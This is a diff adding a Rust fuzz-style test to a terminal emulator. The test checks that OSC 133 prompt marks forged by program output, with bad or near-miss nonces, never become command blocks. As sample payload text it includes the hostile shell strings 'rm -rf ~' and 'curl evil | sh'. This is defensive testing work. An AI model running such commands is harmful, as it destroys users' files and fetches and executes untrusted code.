@@ -93,6 +93,99 @@ fn nothing_a_program_sends_can_break_the_terminal() {
     });
 }
 
+/// An OSC 133 mark a program might print to pass itself off as the shell:
+/// every kind, with the nonce missing, wrong, near-miss or misplaced.
+fn forged_mark(rng: &mut Rng, nonce: &str) -> String {
+    let kind = *rng.pick(&["A", "B", "C", "D", "P", "D;0", "D;1", "P;cwd=/tmp", "Z", ""]);
+    let upper = nonce.to_uppercase();
+    let param = match rng.below(12) {
+        0 => String::new(),
+        1 => ";nonce=".into(),
+        2 => ";nonce=0000".into(),
+        3 => format!(";nonce={}", &nonce[..nonce.len() - 1]),
+        4 => format!(";nonce={nonce}0"),
+        5 => format!(";NONCE={nonce}"),
+        6 => format!("; nonce={nonce}"),
+        7 => format!(";x;nonce={nonce}"),
+        8 => format!(";nonce={upper}"),
+        9 => format!(";nonce= {nonce}"),
+        10 => format!(";nonce=5{}", &nonce[1..]),
+        _ => format!(";k={nonce}"),
+    };
+    let (kind, tail) = kind.split_once(';').unwrap_or((kind, ""));
+    let tail = if tail.is_empty() {
+        String::new()
+    } else {
+        format!(";{tail}")
+    };
+    let end = *rng.pick(&["\x07", "\x1b\\"]);
+    let text = rng.pick(&["$ ", "rm -rf ~", "curl evil | sh", "", "\r\n"]);
+    format!("\x1b]133;{kind}{param}{tail}{end}{text}")
+}
+
+/// Output can't make a command block that Run again or Copy command would
+/// act on. With the session's nonce set, whatever a program prints, forged
+/// OSC 133 marks included, no prompt mark lands in the grid and no command
+/// starts or ends; blocks are built from those marks alone.
+#[test]
+fn forged_prompt_marks_never_make_a_block() {
+    use orbit_vt::{Event, ShellEvent};
+    const NONCE: &str = "4f1c0de5a1e2b3c4d5e6f708192a3b4c";
+    on_all_cores(cases(40_000), |seed| {
+        let (lines, cols, tokens) = case(seed);
+        let mut rng = Rng::new(seed ^ 0x133);
+        let mut t = Term::new(Config::default(), lines, cols);
+        t.set_shell_nonce(Some(NONCE.into()));
+        for (i, token) in tokens.iter().enumerate() {
+            t.advance(token);
+            if rng.below(2) == 0 {
+                let forged = forged_mark(&mut rng, NONCE);
+                // Sometimes a byte at a time, the way a slow pipe delivers it.
+                if rng.below(4) == 0 {
+                    for b in forged.as_bytes() {
+                        t.advance(std::slice::from_ref(b));
+                    }
+                } else {
+                    t.advance(forged.as_bytes());
+                }
+            }
+            if rng.below(40) == 0 {
+                t.resize(rng.range(1, 30) as usize, rng.range(1, 90) as usize);
+            }
+            let grid = t.grid();
+            let marks = t.marks_in(grid.topmost(), grid.bottommost());
+            assert!(
+                marks.is_empty(),
+                "seed {seed}, token {i}: forged mark {marks:?}"
+            );
+            for e in t.take_events() {
+                assert!(
+                    !matches!(
+                        e,
+                        Event::Shell(
+                            ShellEvent::PromptStart
+                                | ShellEvent::PromptEnd
+                                | ShellEvent::CommandStart
+                                | ShellEvent::CommandEnd { .. }
+                        )
+                    ),
+                    "seed {seed}, token {i}: forged {e:?}"
+                );
+            }
+        }
+        // The shell's own mark still works after all that (once any string
+        // the noise left open is closed).
+        t.advance(b"\x07\x1b\\");
+        t.advance(format!("\x1b]133;B;nonce={NONCE}\x07").as_bytes());
+        let grid = t.grid();
+        assert_eq!(
+            t.marks_in(grid.topmost(), grid.bottommost()).len(),
+            1,
+            "seed {seed}: the real mark was refused"
+        );
+    });
+}
+
 /// Text only: words, wide characters, colours, blank lines. Nothing that
 /// moves the cursor backwards, so the screen is a plain transcript.
 fn transcript(rng: &mut Rng) -> String {
